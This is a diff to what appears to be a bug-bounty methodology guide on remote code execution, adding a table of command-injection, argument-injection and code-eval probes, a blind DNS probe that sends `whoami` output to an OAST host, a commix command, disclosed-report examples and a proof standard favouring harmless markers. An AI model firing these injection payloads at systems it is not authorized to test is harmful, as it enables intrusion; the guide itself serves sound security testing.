@@ -245,6 +245,43 @@ pop graphic-context
   payload only when OAST + selective reads are insufficient — never
   drop a persistent shell when a single targeted command will prove it.
 
+## Probe → signal
+
+Prove execution with a **harmless, unique** marker, never a shell first.
+
+| Context | Probe | Vulnerable signal |
+|---|---|---|
+| OS command in a parameter | `;echo BAZ$((6*7))`, `$(echo BAZ$((6*7)))`, `` `id` ``, `| id`, `%0aid` | `BAZ42` / `uid=` in the response |
+| Blind | `;nslookup $(whoami).<id>.oast` / `;sleep 7` | interactsh DNS hit with the user name / 7 s delay vs 0 s control (`exploitation/blind_oob_exploitation`) |
+| Argument injection (no shell) | `--output=/tmp/x`, `-oProxyCommand=`, `--exec`, git `--upload-pack=` | option interpreted (`argument_injection`) |
+| Code eval (Python/JS/Ruby/PHP) | `__import__('os').popen('id').read()`, `require('child_process').execSync('id')`, `` `id` ``, `system('id')` | output reflected |
+| Template engines | see `ssti` | |
+| Deserialization | see `insecure_deserialization` / `exploitation/deserialization_gadgets` | |
+| File upload / write | executable written to webroot | see `insecure_file_uploads` |
+| Known product CVE | version-gated PoC | see `exploitation/version_1day` |
+
+Use `commix --url ... --batch --level=2` for systematic command-injection probing at low rate.
+
+## Real-world patterns
+
+`search_disclosed_reports(query="rce <feature>", vuln_class="rce")`:
+
+- X/Twitter #591295 — potential pre-auth RCE on a VPN appliance ($20,160).
+- GitLab #658013 — git flag injection → file overwrite → RCE ($12,000); #587854 — local file overwrite leading to command execution.
+- Shopify #422944 — RCE through bulk customer update.
+- Semrush #403417, Starbucks #506646 — RCE via file upload.
+
+## Proof standard (Baz)
+
+- One command, harmless output: `id`, `hostname`, `whoami` (Windows), or a marker computation. Capture via `evidence_steps` (`expect: "uid="`).
+- Fingerprint the context (container vs host — `host/sandbox_escape` §1) before claiming "server compromise".
+- Cleanup notes and the `untested` line from `exploitation/post_exploitation`.
+
+## Triage reality
+
+- Rejected: "RCE" in your own sandbox/notebook feature by design, client-side code execution called RCE, self-only execution in a browser.
+- Critical: any server-side command/code execution on the target's infrastructure; pre-auth raises payouts substantially.
+
 ## Summary
 
 RCE is a property of the execution boundary. Find the sink, establish a quiet oracle, and escalate to durable control only as far as necessary. Validate across transports and environments; defenses often differ per code path.
